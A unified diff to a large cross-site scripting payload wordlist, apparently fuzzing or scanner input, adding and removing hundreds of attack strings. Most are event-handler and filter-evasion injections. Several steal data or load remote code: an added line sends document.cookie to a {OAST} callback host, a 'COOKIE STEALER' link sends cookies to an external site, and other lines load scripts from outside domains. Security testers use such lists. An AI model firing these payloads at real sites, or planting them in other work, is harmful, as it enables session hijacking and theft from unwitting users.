@@ -1,7 +1,14 @@
 !--" /><script>alert('xss');</script>
 "
+" accesskey=x onclick=alert(1) x="
+" autofocus onfocus=alert(1) x="
+" onclick=alert(1)//
 " onclick=alert(1)//<button ‘ onclick=alert(1)//> */ alert(1)//
+" onfocus=alert(1) autofocus="
 " onfocus=alert(document.domain) "> <"
+" onmouseover=alert(1) x="
+" style=animation-name:rotation onanimationstart=alert(1) x="
+"%20onfocus=alert(1)%20autofocus%20x="
 "'>confirm&lpar;1)</Script><Svg><Script/1='
 "'`><\x00img src=xxx:x onerror=javascript:alert(1)>
 "'`><\x3Cimg src=xxx:x onerror=javascript:alert(1)>
@@ -11,6 +18,8 @@
 ")
 ");
 ")>
+"+alert(1)+"
+"-alert(1)-"
 "-eval("window['pro'%2B'mpt'](8)")-"
 "-prompt(8)-"
 "/>
@@ -24,8 +33,10 @@
 "/><img/onerror=\x22javascript:alert(1)\x22src=xxx:x />
 "/><img/onerror=\x27javascript:alert(1)\x27src=xxx:x />
 "/><img/onerror=\x60javascript:alert(1)\x60src=xxx:x />
+"/onmouseover=alert(1)//
 ";>;<;BODY onload!#$%&;()*~+-_.,:;?@[/|\]^`=alert(";XSS";)>;
 ";a=prompt,a()//
+";alert(1)//
 ">
 ">/KinG-InFeT.NeT/><script>alert(document.cookie)</script>
 ">/XaDoS/><script>alert(document.cookie)</script><script src="http://www.site.com/XSS.js"></script>
@@ -48,6 +59,7 @@
 "><img src=1 onerror=alert(1)>.gif
 "><img src=x id=dmFyIGE9ZG9jdW1lbnQuY3JlYXRlRWxlbWVudCgic2NyaXB0Iik7YS5zcmM9Imh0dHBzOi8vaGFja2Vyb25lb2ZqYWFhaC54c3MuaHQiO2RvY3VtZW50LmJvZHkuYXBwZW5kQ2hpbGQoYSk7 onerror=eval(atob(this.id))>
 "><img src=x onerror=alert('XSS');>
+"><img src=x onerror=alert(1)>
 "><img src=x onerror=alert(String.fromCharCode(88,83,83));>
 "><img src=x onerror=javascript:alert("1")>
 "><img src=x onerror=javascript:alert("A")>
@@ -74,9 +86,11 @@
 "><script src=//brutelogic.com.br&sol;1.js&num;
 "><script src=data:&comma;alert(1)//
 "><script src=https://hackeroneofjaaah.xss.ht></script>
+"><script src=https://{OAST}></script>
 "><script>alert("XSS by \nxss")</script>><marquee><h1>XSS by xss</h1></marquee>
 "><script>alert('XSS')</script>
 "><script>alert(0)</script>
+"><script>alert(1)</script>
 "><script>alert(1337)</script>"><script>alert("XSS by \nxss</h1></marquee>
 "><script>alert(String.fromCharCode(66, 108, 65, 99, 75, 73, 99, 101))</script>
 "><script>alert(String.fromCharCode(88,83,83))</script>
@@ -87,6 +101,7 @@
 "><svg/onload=alert(1)>"@x.y
 "><svg/onload=alert(String.fromCharCode(88,83,83))>
 "><svg><script/xlink:href="data:,alert(1)     <svg><script/xlink:href=data:,alert(1)></script>     <frameset/onpageshow=alert(1)>
+"><zq>
 ">><marquee><img src=x onerror=confirm(1)></marquee>" ></plaintext\></|\><plaintext/onmouseover=prompt(1) ><script>prompt(1)</script>@gmail.com<isindex formaction=javascript:alert(/XSS/) type=submit>'-->" ></script><script>alert(1)</script>"><img/id="confirm&lpar; 1)"/alt="/"src="/"onerror=eval(id&%23x29;>'"><img src="http: //i.imgur.com/P8mL8.jpg">
 "`'><script>-javascript:alert(1)</script>
 "`'><script>\x00javascript:alert(1)</script>
@@ -134,37 +149,51 @@
 "onclick=prompt(8)><svg/onload=prompt(8)>"@x.y
 "onmouseover=alert(1) //
 "onmouseover=alert(1)//
+"}alert(1);{"
 #
 #"><img src=M onerror=alert('XSS');>
 #0000108&#0000101&#0000114&#0000116&#0000040&#0000039&#0000088&#0000083&#0000083&#0000039&#0000041>
+#{alert(1)}
+${7*7}
 ${``[class extends[alert``]{}]}
 ${alert(1)}
+%00<svg onload=alert(1)>
 %01Jav%09asc%09ript:https://DOMAIN/%250Acon%09firm%25%281%25%29
+%09javascript:alert(1)
 %0A%0D%0A%3Cscript%3Ealert(1)%3C/script%3E
 %0D%0ALocation:%0D%0AContent-Type:text/html%0D%0AX-XSS-Protection%3a0%0D
 %0D%0ALocation://x:1%0D%0AContent-Type:text/html%0D%0A%0D%0A%3Cscript
+%22%3E%3Csvg%20onload%3Dalert(1)%3E
 %22%3e%3cscript%3ealert('XSS')%3c/script%3e
 %22/%3E%3CBODY%20onload=’document.write(%22%3Cs%22%2b%22cript%20src=http://my.box.com/xss.js%3E%3C/script%3E%22)’%3E
 %22;alert%28%27RVRSH3LL_XSS%29//
 %22><svg%20onload=confirm(1);>
 %2522%253E%253Csvg%2520o%256Eload%253Dalert%25281%2529%253E
 %253Cscript%253Ealert('XSS')%253C%252Fscript%253E
+%253Cscript%253Ealert(1)%253C%252Fscript%253E
 %253Csvg%2520o%256Eload%253Dalert%25281%2529%253E
+%253Czq%253E
 %253cscript%253ealert(1)%253c/script%253e
 %253cscript%253ealert(document.cookie)%253c/script%253e
 %27%22--%3E%3C%2Fstyle%3E%3C%2Fscript%3E%3Cscript%3ERWAR%280x00010E%29%3C%2Fscript%3E
 %2BACIAPgA8-script%2BAD4-alert%28document.location%29%2BADw-%2Fscript%2BAD4APAAi-
 %2BADw-script+AD4-alert(document.location)%2BADw-/script%2BAD4-
 %3C
+%3Cscript%3Ealert(1)%3C/script%3E
 %3Cscript%3Exhr=new%20ActiveXObject%28%22Msxml2.XMLHTTP%22%29;xhr.open%28%22GET%22,%22/xssme2%22,true%29;xhr.onreadystatechange=function%28%29{if%28xhr.readyState==4%26%26xhr.status==200%29{alert%28xhr.responseText.match%28/%27%28[^%27]%2b%29/%29[1]%29}};xhr.send%28%29;%3C/script%3E
+%3Csvg%20onload%3Dalert(1)%3E
 %3Csvg%2Fx%3D%22%3E%22%2F%3Cscript%3Ealert(%22xss%22)%3C%2Fscript%3E()%2F%2F
 %3Csvg/x=%22%3E%22/%3Cscript%3Ealert(document.cookie)%3C/script%3E()//
 %3Cx onxxx=alert(1)
+%3Czq%3E
 %3Ealert(1)%3C/script%3E
 %3cscript%3ealert('XSS')%3c/script%3e
 %BCscript%BEalert(%A2XSS%A2)%BC/script%BE
+%C0%BCscript%C0%BEalert(1)%C0%BC/script%C0%BE
 %CA%BA>%EF%BC%9Csvg/onload%EF%BC%9Dalert%EF%BC%881)>
+%EF%BC%9Csvg onload=alert(1)%EF%BC%9E
 %u003Csvg onload=alert(1)>
+%u003csvg onload=alert(1)%u003e
 %u3008svg onload=alert(2)>
 %uFF1Csvg onload=alert(3)>
 &#0000060
@@ -178,7 +207,9 @@ ${alert(1)}
 &#34;&#62;<h1/onmouseover='\u0061lert(1)'>%00
 &#34;&#62;<svg><style>{-o-link-source&colon;'<body/onload=confirm(1)>'
 &#39;&#88;&#83;&#83;&#39;&#41;>
+&#39;-alert(1)-&#39;
 &#60
+&#60;script&#62;alert(1)&#60;/script&#62;
 &#X000003C
 &#X000003C;
 &#X000003c
@@ -227,10 +258,12 @@ ${alert(1)}
 &#x3C;
 &#x3c
 &#x3c;
+&#x6A;avascript:alert(1)
 &<script>document.vulnerable=true;</script>
 &LT
 &LT;
 &apos;&apos;;!--&quot;&lt;XSS&gt;=&amp;{()}
+&apos;-alert(1)-&apos;
 &apos;;alert(String.fromCharCode(88,83,83))//\&apos;;alert(String.fromCharCode(88,83,83))//&quot;;alert(String.fromCharCode(88,83,83))//\&quot;;alert(String.fromCharCode(88,83,83))//--&gt;&lt;/SCRIPT&gt;&quot;&gt;&apos;&gt;&lt;SCRIPT&gt;alert(String.fromCharCode(88,83,83))&lt;/SCRIPT&gt;
 &lt
 &lt;
@@ -440,17 +473,23 @@ ${alert(1)}
 &lt;XSS STYLE=\"xss&#58;expression(alert('XSS'))\"&gt;
 &lt;br size=\&quot;&amp;{alert(&#039;XSS&#039;)}\&quot;&gt;
 &lt;iframe src=http&#58;//ha&#46;ckers&#46;org/scriptlet&#46;html&gt;
+&lt;script&gt;alert(1)&lt;/script&gt;
 &lt;scrscriptipt&gt;alert(1)&lt;/scrscriptipt&gt;
 &lt;t&#58;set attributeName=\"innerHTML\" to=\"XSS&lt;SCRIPT DEFER&gt;alert(&quot;XSS&quot;)&lt;/SCRIPT&gt;\"&gt;
+&lt;zq&gt;
+&quot; onmouseover=alert(1) x=&quot;
 &quot;&gt;&lt;BODY onload!#$%&amp;()*~+-_.,:;?@[/|\]^`=alert(&quot;XSS&quot;)&gt;
 &{document.vulnerable=true;};
 '
+' autofocus onfocus=alert(1) x='
 ' onmouseover=alert(/XSS/)
+' onmouseover=alert(1) x='
 '""><script language="JavaScript"> alert('X \nS \nS');</script>
 '">
 '"></title><script>alert("XSS by \nxss")</script>><marquee><h1>XSS by xss</h1></marquee>
 '"></title><script>alert(1111)</script>
 '"></title><script>alert(1337)</script>><marquee><h1>XSS by xss</h1></marquee>
+'"><zq>
 '">><marquee><h1>XSS</h1></marquee>
 '">><script>alert('XSS')</script>
 '"`><script>/* *\x2Fjavascript:alert(1)// */</script>
@@ -462,6 +501,7 @@ ${alert(1)}
 '); alert('XSS
 '); alert('xss'); var x='
 ')>
+'+alert(1)+'
 '-alert(1)-'
 '-alert(1)-'<svg>
 '-alert(1)//
@@ -474,6 +514,7 @@ ${alert(1)}
 ';';;!--";<;XSS>;=&;{()}
 ';;alert(String.fromCharCode(88,83,83))//\';;alert(String.fromCharCode(88,83,83))//";;alert(String.fromCharCode(88,83,83))//\";;alert(String.fromCharCode(88,83,83))//-->;<;/SCRIPT>;";>;';>;<;SCRIPT>;alert(String.fromCharCode(88,83,83))<;/SCRIPT>;
 ';a=prompt,a()//
+';alert(1)//
 ';alert(String&#46;fromCharCode(88,83,83))//\';alert(String&#46;fromCharCode(88,83,83))//\";alert(String&#46;fromCharCode(88,83,83))//\\";alert(String&#46;fromCharCode(88,83,83))//--&gt;&lt;/SCRIPT&gt;\"&gt;'&gt;&lt;SCRIPT&gt;alert(String&#46;fromCharCode(88,83,83))&lt;/SCRIPT&gt;
 ';alert(String.fromCharCode(88,83,83))//';alert(String. fromCharCode(88,83,83))//";alert(String.fromCharCode (88,83,83))//";alert(String.fromCharCode(88,83,83))//-- ></SCRIPT>">'><SCRIPT>alert(String.fromCharCode(88,83,83)) </SCRIPT>
 ';alert(String.fromCharCode(88,83,83))//';alert(String.fromCharCode(88,83,83))//";
@@ -489,12 +530,16 @@ ${alert(1)}
 '></select><script>alert(123)</script>
 '><SCRIPT>alert(String.fromCharCode(88,83,83))</SCRIPT><img src="" alt='
 '><img src=x onError=prompt("OpenBugBounty")>
+'><img src=x onerror=alert(1)>
 '><img+sRc=l+oNerrOr=prompt(document.cookie)+x>
+'><script>alert(1)</script>
+'><zq>
 '>><marquee><h1>XSS</h1></marquee>
 '>alert(1)</script><script/1='
 '`"><\x00script>javascript:alert(1)</script>
 '`"><\x3Cscript>javascript:alert(1)</script>
 'onload=alert(1)><svg/1='
+'};alert(1);//
 '}alert(1)%0A{'
 '}alert(1);{'
 (alert)(1)
@@ -502,12 +547,16 @@ ${alert(1)}
 */alert(1)">'onload="/*<svg/1='
 */alert(1)</script><script>/*
 +ACIAPgA8-script+AD4-alert(document.location)+ADw-/script+AD4APAAi-
++ADw-script+AD4-alert(1)+ADw-/script+AD4-
 +ADw-script+AD4-alert(document.location)+ADw-/script+AD4-
+--!><svg onload=alert(1)>
 --><!-- ---> <img src=xxx:x onerror=javascript:alert(1)> -->
 --><!-- --\x00> <img src=xxx:x onerror=javascript:alert(1)> -->
 --><!-- --\x21> <img src=xxx:x onerror=javascript:alert(1)> -->
 --><!-- --\x3E> <img src=xxx:x onerror=javascript:alert(1)> -->
 --></script></title></style>"/</textarea><a' onclick=alert()//>*/alert()/*
+--><svg onload=alert(1)>
+-alert(1)-
 -alert(1)//\
 -alert(1)}//\
 /'>
@@ -524,12 +573,12 @@ ${alert(1)}
 0\"autofocus/onfocus=alert(1)--><video/poster/onerror=prompt(2)>"-confirm(3)-"
 1"><svg onload=alert(1)>
 1'"><img/src/onerror=.1|alert``>
+1;alert(1)
 1<a href=#><line xmlns=urn:schemas-microsoft-com:vml style=behavior:url(#default#vml);position:absolute href=javascript:javascript:alert(1) strokecolor=white strokeweight=1000px from=0 to=1000 /></a>
 1<animate/xmlns=urn:schemas-microsoft-com:time style=behavior:url(#default#time2) attributename=innerhtml values=&lt;img/src=&quot;.&quot;onerror=javascript:alert(1)&gt;>
 1<set/xmlns=`urn:schemas-microsoft-com:time` style=`beh&#x41vior:url(#default#time2)` attributename=`innerhtml` to=`&lt;img/src=&quot;x&quot;onerror=javascript:alert(1)&gt;`>
 1<svg onload=alert(1)>
 1script3document.vulnerable=true;1/script3
-1⁄4script3⁄4alert(¢XSS¢)1⁄4/script3⁄4
 : \');confirm(1);//
 ;
 <! foo="><script>alert(1)</script>">
@@ -579,6 +628,8 @@ ${alert(1)}
 </br style=a:expression(alert())>
 </font>/<svg><style>{src&#x3A;'<style/onload=this.onload=confirm(1)>'</font>/</style>
 </html>
+</iframe><svg onload=alert(1)>
+</noscript><svg onload=alert(1)>
 </plaintext\></|\><plaintext/onmouseover=prompt(1)
 </scrip</script>t><img src =q onerror=prompt(8)>
 </script>     <script>[class extends[alert``]{}]</script>
@@ -594,15 +645,21 @@ ${alert(1)}
 </script><svg onload=alert(1)>
 </script><svg><script>alert(1)-%26apos%3B
 </script><svg><script>alert(1)//
+</select><svg onload=alert(1)>
 </style &#32;><script &#32; :-(>/**/alert(document.location)/**/</script &#32; :-(
 </style></scRipt><scRipt>alert(1)</scRipt>
+</style><svg onload=alert(1)>
 </svg>''<svg><script 'AQuickBrownFoxJumpsOverTheLazyDog'>alert&#x28;1&#x29; {Opera}
 </tag><svg onload=alert(1)>
 </textarea>'"><script>alert(document.cookie)</script>
 </textarea><iframe src=https://crowdshield.com/.testing/xss_vuln.html onload=prompt(25) onmouseover=alert(26) onerror=prompt(27)><!--//*INJECTX
 </textarea><script>alert(/xss/)</script>
+</textarea><svg onload=alert(1)>
 </title><SCRIPT>document.vulnerable=true;</script>
 </title><script>alert(/xss/)</script>
+</title><svg onload=alert(1)>
+</xmp><svg onload=alert(1)>
+</zq>
 <;!--#exec cmd=";/bin/echo ';<;SCRIPT SRC';";-->;<;!--#exec cmd=";/bin/echo ';=http://ha.ckers.org/xss.js>;<;/SCRIPT>;';";-->;
 <;!--[if gte IE 4]>;
 <;/TITLE>;<;SCRIPT>;alert("XSS");<;/SCRIPT>;
@@ -1004,6 +1061,7 @@ ${alert(1)}
 <STYLE>li {list-style-image: url(\"javascript:alert('XSS')\");}</STYLE><UL><LI>XSS
 <SVG ONLOAD=&#97&#108&#101&#114&#116(1)>
 <SVg </onlOad ="1> (_=prompt,_(1)) "">
+<ScRiPt>alert(1)</sCrIpT>
 <ScRiPt>alert(1)</sCriPt>
 <ScRipT 5-0*3+9/3=>prompt(1)</ScRipT giveanswerhere=?
 <Script>alert(1)</Script>
@@ -1030,6 +1088,8 @@ ${alert(1)}
 <a aa aaa aaaa aaaaa aaaaaa aaaaaaa aaaaaaaa  aaaaaaaaa aaaaaaaaaa  href=j&#97v&#97script&#x3A;&#97lert(1)>ClickMe
 <a aa aaa aaaa aaaaa aaaaaa aaaaaaa aaaaaaaa aaaaaaaaa aaaaaaaaaa href=j&#97v&#97script&#x3A;&#97lert(1)>ClickMe
 <a aa aaa aaaa aaaaa aaaaaa aaaaaaa aaaaaaaa aaaaaaaaa aaaaaaaaaa href=j&#97v&#97script:&#97lert(1)>ClickMe
+<a href="#" onclick="alert(1)">x</a>
+<a href="&#106;avascript:alert(1)">click</a>
 <a href="\x00javascript:javascript:alert(1)" id="fuzzelement1">test</a>
 <a href="\x01javascript:javascript:alert(1)" id="fuzzelement1">test</a>
 <a href="\x02javascript:javascript:alert(1)" id="fuzzelement1">test</a>
@@ -1090,6 +1150,7 @@ ${alert(1)}
 <a href="jAvAsCrIpT&colon;alert&lpar;1&rpar;">X</a>
 <a href="jav&#65ascript:javascript:alert(1)">test1</a>
 <a href="jav&#97ascript:javascript:alert(1)">test1</a>
+<a href="jav&#x09;ascript:alert(1)">click</a>
 <a href="javas\x00cript:javascript:alert(1)" id="fuzzelement1">test</a>
 <a href="javas\x01cript:javascript:alert(1)" id="fuzzelement1">test</a>
 <a href="javas\x02cript:javascript:alert(1)" id="fuzzelement1">test</a>
@@ -1106,6 +1167,7 @@ ${alert(1)}
 <a href="javas\x0Dcript:javascript:alert(1)" id="fuzzelement1">test</a>
 <a href="javascript#document.vulnerable=true;">
 <a href="javascript&colon;\u0061&#x6C;&#101%72t&lpar;1&rpar;"><button>
+<a href="javascript&colon;alert(1)">click</a>
 <a href="javascript:alert(1)" onmouseover=alert(1)>INJECTX HOVER</a>
 <a href="javascript:javascript:alert(1)"><event-source src="data:application/x-dom-event-stream,Event:click%0Adata:XXX%0A%0A">
 <a href="javascript:void(0)" onmouseover=&NewLine;javascript:alert(1)&NewLine;>X</a>
@@ -1120,6 +1182,8 @@ ${alert(1)}
 <a href=javas&#99;ript:alert(1)>
 <a href=javascript&colon;alert&lpar;document&period;cookie&rpar;>Click Here</a>
 <a href=javascript:alert(1)>click
+<a href=javascript:alert(1)>click</a>
+<a id=x tabindex=1 onfocus=alert(1)></a>
 <a onclick="javascript:document.location='https://crowdshield.com/.testing/iframe_injection.php?cookie='+document.cookie;">INJECTX COOKIE STEALER!</a>
 <a onmouseover="alert(document.cookie)">xxs link</a>
 <a onmouseover=alert(document.cookie)>xxs link</a>
@@ -1130,8 +1194,10 @@ ${alert(1)}
 <a target="x" href="xssme?xss=<script>find('cookie'); var doc = getSelection().getRangeAt(0).startContainer.ownerDocument; console.log(doc); var xpe = new XPathEvaluator(); var nsResolver = xpe.createNSResolver(doc); var result = xpe.evaluate('//script/text()', doc, nsResolver, 0, null); alert(result.iterateNext().data.match(/cookie = '(.*?)'/)[1])</script>
 <a target="x" href="xssme?xss=<script>function x(window) { eval(location.hash.substr(1)) }</script><iframe src=%22javascript:parent.x(window);%22></iframe>#var xhr = new window.XMLHttpRequest();xhr.open('GET', '.', true);xhr.onload = function() { alert(xhr.responseText.match(/cookie = '(.*?)'/)[1]) };xhr.send();
 <a target="x" href="xssme?xss=<script>var cl=Components;var fcc=String.fromCharCode;doc=cl.lookupMethod(top, fcc(100,111,99,117,109,101,110,116) )( );cl.lookupMethod(doc,fcc(119,114,105,116,101))(doc.location.hash)</script>#<iframe src=data:text/html;base64,PHNjcmlwdD5ldmFsKGF0b2IobmFtZSkpPC9zY3JpcHQ%2b name=ZG9jPUNvbXBvbmVudHMubG9va3VwTWV0aG9kKHRvcC50b3AsJ2RvY3VtZW50JykoKTt2YXIgZmlyZU9uVGhpcyA9ICBkb2MuZ2V0RWxlbWVudEJ5SWQoJ3NhZmUxMjMnKTt2YXIgZXZPYmogPSBkb2N1bWVudC5jcmVhdGVFdmVudCgnTW91c2VFdmVudHMnKTtldk9iai5pbml0TW91c2VFdmVudCggJ2NsaWNrJywgdHJ1ZSwgdHJ1ZSwgd2luZG93LCAxLCAxMiwgMzQ1LCA3LCAyMjAsIGZhbHNlLCBmYWxzZSwgdHJ1ZSwgZmFsc2UsIDAsIG51bGwgKTtldk9iai5fX2RlZmluZUdldHRlcl9fKCdpc1RydXN0ZWQnLGZ1bmN0aW9uKCl7cmV0dXJuIHRydWV9KTtmdW5jdGlvbiB4eChjKXtyZXR1cm4gdG9wLlNhZmUuZ2V0KCl9O2FsZXJ0KHh4KGV2T2JqKSk></iframe>
+<a"/onclick=(confirm)()>click
 <a&#32;href&#61;&#91;&#00;&#93;"&#00; onmouseover=prompt&#40;1&#41;&#47;&#47;">XYZ</a
 <a/href="javascript:&#13; javascript:prompt(1)"><input type="X">
+<a/href=javascript&colon;alert&lpar;1&rpar;>click
 <applet code="javascript:confirm(document.cookie);">
 <applet onError applet onError="javascript:javascript:alert(1)"></applet onError>
 <applet onReadyStateChange applet onReadyStateChange="javascript:javascript:alert(1)"></applet onReadyStateChange>
@@ -1141,10 +1207,13 @@ ${alert(1)}
 <audio src onloadstart=alert(1)>
 <audio src=1 href=1 onerror="javascript:alert(1)"></audio>
 <audio src=1 onerror=alert(1)>
+<audio src=x onerror=alert(1)>
 <b <script>alert(1)</script>0
+<b style="transition:outline 1s" ontransitionend=alert(1) tabindex=1 id=x>
 <base HREF="javascript:document.vulnerable=true;//">
 <base href="javascript:/"><a href="**/alert(1)"><base href="javascript:/"><a href="**/alert(1)">
 <base href=//0>
+<base href=//{OAST}/>
 <base target="<script>alert(1)</script>"><a href="javascript:name">CLICK</a>
 <bgsound SRC="javascript:document.vulnerable=true;">
 <bgsound onPropertyChange bgsound onPropertyChange="javascript:javascript:alert(1)"></bgsound onPropertyChange>
@@ -1213,6 +1282,7 @@ ${alert(1)}
 <details open ontoggle=window[490837..toString(1<<5)](atob('YWxlcnQoMSk='))>
 <details/open/ontoggle="alert`1`">
 <details/open/ontoggle="self['wind'%2b'ow']['one'%2b'rror']=self['wind'%2b'ow']['ale'%2b'rt'];throw/**/self['doc'%2b'ument']['domain'];">
+<dialog open onclose=alert(1)><form method=dialog><button>x
 <div  style="position:absolute;top:0;left:0;width:100%;height:100%"  onmouseover="prompt(1)" onclick="alert(1)">x</button>?
 <div STYLE="background-image: url(&#1;javascript:document.vulnerable=true;)">
 <div STYLE="background-image: url(javascript:document.vulnerable=true;)">
@@ -1243,6 +1313,7 @@ ${alert(1)}
 <div style="xg-p:absolute;top:0;left:0;width:100%;height:100%" onmouseover="prompt(1)" onclick="alert(1)">x</button>
 <div style=content:url(%(svg)s)></div>
 <div style=width:1px;filter:glow onfilterchange=javascript:alert(1)>x
+<div v-html="'<img src=x onerror=alert(1)>'">
 <div/onmouseover='alert(1)'> style="x:">
 <div/style="width:expression(confirm(1))">X</div> {IE7}
 <embed code="http://businessinfo.co.uk/labs/xss/xss.swf" allowscriptaccess=always>
@@ -1280,10 +1351,12 @@ ${alert(1)}
 <form><input formaction=javascript:alert(1) type=image value=click>
 <form><input formaction=javascript:alert(1) type=submit value=click>
 <form><isindex formaction="javascript&colon;confirm(1)"
+<form><math><mtext></form><form><mglyph><style></math><img src onerror=alert(1)>
 <form><textarea &#13; onkeyup='\u0061\u006C\u0065\u0072\u0074&#x28;1&#x29;'>
 <frameset onBlur frameset onBlur="javascript:javascript:alert(1)"></frameset onBlur>
 <frameset onFocus frameset onFocus="javascript:javascript:alert(1)"></frameset onFocus>
 <frameset onScroll frameset onScroll="javascript:javascript:alert(1)"></frameset onScroll>
+<frameset onload=alert(1)>
 <frameset onload=alert(123)>
 <frameset onload=javascript:alert(1)>
 <frameset onload=javascript:javascript:alert(1)></frameset>
@@ -1323,6 +1396,7 @@ ${alert(1)}
 <iframe onbeforeload iframe onbeforeload="javascript:javascript:alert(1)"></iframe onbeforeload>
 <iframe onload iframe onload="javascript:javascript:alert(1)"></iframe onload>
 <iframe onload=%22write('<script>'%2Blocation.hash.substr(1)%2B'</script>')%22></iframe>#var xhr = new XMLHttpRequest();xhr.open('GET', 'http://xssme.html5sec.org/xssme2', true);xhr.onload = function() { alert(xhr.responseText.match(/cookie = '(.*?)'/)[1]) };xhr.send();
+<iframe onload=alert(1)>
 <iframe src iframe src="javascript:javascript:alert(1)"></iframe src>
 <iframe src=""/srcdoc='&lt;svg onload&equals;alert&lpar;1&rpar;&gt;'>
 <iframe src=""/srcdoc='<svg onload=alert(1)>'>
@@ -1350,7 +1424,9 @@ ${alert(1)}
 <iframe src=javascript&colon;alert&lpar;document&period;location&rpar;>
 <iframe src=javascript:alert(1)>
 <iframe srcdoc="&LT;iframe&sol;srcdoc=&amp;lt;img&sol;src=&amp;apos;&amp;apos;onerror=javascript:alert(1)&amp;gt;>">
+<iframe srcdoc="&lt;img src=x onerror=alert(1)&gt;">
 <iframe srcdoc="&lt;svg/onload=alert()&gt;">
+<iframe srcdoc="<svg onload=alert(1)>">
 <iframe srcdoc='&lt;body onload=prompt&lpar;1&rpar;&gt;'>
 <iframe srcdoc=<svg/o&#x6Eload&equals;alert&lpar;1)&gt;>
 <iframe style="position:absolute;top:0;left:0;width:100%;height:100%" onmouseover="prompt(1)">
@@ -1370,6 +1446,7 @@ ${alert(1)}
 <image src/onerror=prompt(8)>
 <image src="javascript:alert(1)">
 <image src=1 href=1 onerror="javascript:alert(1)"></image>
+<image src=x onerror=alert(1)>
 <image src\r\n=valid.jpg onloadend='new class extends (co\u006efir\u006d)/**/`` &lcub;&rcub;'>
 <image/src/onerror=prompt(8)>
 <img  src="x:gif" onerror="window['al\u0065rt'](0)"></img>
@@ -1420,8 +1497,8 @@ ${alert(1)}
 <img src='1' onerror/=alert(0) />
 <img src='1' onerror='alert(0)' <
 <img src=1 alt=al lang=ert onerror=top[alt+lang](0)>
+<img src=1 alt=al lang=ert onerror=top[alt+lang](1)>
 <img src=1 href=1 onerror="javascript:alert(1)"></img>
-<img src=1 onerror="s=document.createElement('script');s.src='http://xss.rocks/xss.js';document.body.appendChild(s);"
 <img src=1 onerror=alert(1)>
 <img src=`%00`&NewLine; onerror=alert(1)&NewLine;
 <img src=``&NewLine; onerror=alert(1)&NewLine;
@@ -1433,16 +1510,32 @@ ${alert(1)}
 <img src=javascript:alert(&quot;XSS&quot;)>
 <img src=something onauxclick="new Function `al\ert\`xss\``">
 <img src=x oneonerrorrror=alert(String.fromCharCode(88,83,83));>
+<img src=x onerror="alert(1)"//
+<img src=x onerror=&#97;&#108;&#101;&#114;&#116;(1)>
+<img src=x onerror=(alert)(1)>
+<img src=x onerror=\u0061lert(1)>
 <img src=x onerror=\x00"javascript:alert(1)">
 <img src=x onerror=\x09"javascript:alert(1)">
 <img src=x onerror=\x10"javascript:alert(1)">
 <img src=x onerror=\x11"javascript:alert(1)">
 <img src=x onerror=\x12"javascript:alert(1)">
 <img src=x onerror=\x32"javascript:alert(1)">
+<img src=x onerror=alert&#40;1&#41;>
 <img src=x onerror=alert('XSS');>
+<img src=x onerror=alert(1) <!--
+<img src=x onerror=alert(1)>
 <img src=x onerror=alert(String.fromCharCode(88,83,83));>
+<img src=x onerror=alert(document.domain)>
+<img src=x onerror=alert?.(1)>
+<img src=x onerror=eval(atob('YWxlcnQoMSk='))>
+<img src=x onerror=fetch('//{OAST}/?'+document.cookie)>
+<img src=x onerror=location='javascript:alert%281%29'>
 <img src=x onerror=prompt(1)>//INJECTX
 <img src=x onerror=prompt(document.domain) onerror=prompt(document.domain) onerror=prompt(document.domain)>
+<img src=x onerror=self[`alert`](1)>
+<img src=x onerror=throw/a/,Uncaught=1,g=alert,a=URL+0,onerror=eval,/1/g+a[12]+[1]+a[13]>
+<img src=x onerror=top['al'+'ert'](1)>
+<img src=x onerror=window['al'+'ert'](1)>
 <img src=x onload=prompt(1) onerror=alert(1) onmouseover=prompt(1)>
 <img src=x:alert(alt) onerror=eval(src) alt=0>
 <img src=x:alert(alt) onerror=eval(src) alt=xss>
@@ -1461,16 +1554,21 @@ ${alert(1)}
 <img src\x13=x onerror="javascript:alert(1)">
 <img src\x32=x onerror="javascript:alert(1)">
 <img src\x47=x onerror="javascript:alert(1)">
+<img%09src=x%09onerror=alert(1)>
+<img%0Asrc=x%0Aonerror=alert(1)>
+<img%0Csrc=x%0Conerror=alert(1)>
 <img%20id=%26%23x101;%20src=x%20onerror=%26%23x101;;alert`1`;>
 <img/&#09;&#10;&#11; src=`~` onerror=prompt(1)>
 <img/id="alert&lpar;&#x27;XSS&#x27;&#x29;\"/alt=\"/\"src=\"/\"onerror=eval(id&#x29;>
 <img/id="alert('XSS')\"/alt=\"/\"src=\"/\"onerror=eval(id)>
+<img/src/onerror=alert(1)>
 <img/src/onerror=prompt(8)>
 <img/src='http://i.imgur.com/P8mL8.jpg' onmouseover=&Tab;prompt(1)
 <img/src='x'onerror=alert(1)>//INJECTX
 <img/src=@&#32;&#13; onerror = prompt('&#49;')
 <img/src=`%00` onerror=this.onerror=confirm(1)
 <img/src=`` onerror=this.onerror=confirm(1)
+<img/src=x/onerror=alert(1)>
 <img[a][b][c]src[d]=x[e]onerror=[f]"alert(1)">
 <img\x10src=x onerror="javascript:alert(1)">
 <img\x11src=x onerror="javascript:alert(1)">
@@ -1481,6 +1579,8 @@ ${alert(1)}
 <input autofocus onblur=alert(1)>
 <input autofocus onfocus=alert(1)>
 <input autofocus onfocus=alert(1)>//INJECTX
+<input ng-focus=$event.view.alert(1) autofocus>
+<input onblur=alert(1) autofocus><input autofocus>
 <input onblur=javascript:alert(1) autofocus><input autofocus>
 <input onblur=write(XSS) autofocus><input autofocus>
 <input onfocus=javascript:alert(1) autofocus>
@@ -1494,6 +1594,7 @@ ${alert(1)}
 <input/onmouseover="javaSCRIPT&colon;confirm&lpar;1&rpar;"
 <isindex action=javascript:alert(1) type=submit value=click>
 <isindex formaction=javascript:alert(1) type=submit value=click>
+<isindex type=image src=1 onerror=alert(1)>
 <isindex type=image src=1 onerror=alert(XSS)>
 <isindex x="javascript:" onmouseover="alert(XSS)">
 <isindex/autofocus/onfocus=alert()>
@@ -1504,6 +1605,7 @@ ${alert(1)}
 <link rel="import" href="data:x,<script>alert(1)</script>     <script>Array.from1${alert}3${window}2</script>
 <link rel="stylesheet" href="javascript:document.vulnerable=true;">
 <link rel=import href="data:text/html&comma;&lt;script&gt;alert(1)&lt;&sol;script&gt;
+<link rel=import href=//{OAST}>
 <link rel=stylesheet href=data:,*%7bx:expression(javascript:alert(1))%7d
 <link/rel=prefetch import href=data:q;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg>
 <marguee/onstart=alert(1)>//INJECTX
@@ -1522,13 +1624,14 @@ ${alert(1)}
 <math><a xlink:href="//jsfiddle.net/t846h/">click
 <math><brute href=javascript:alert(1)>click
 <math><brute xlink:href=javascript:alert(1)>click
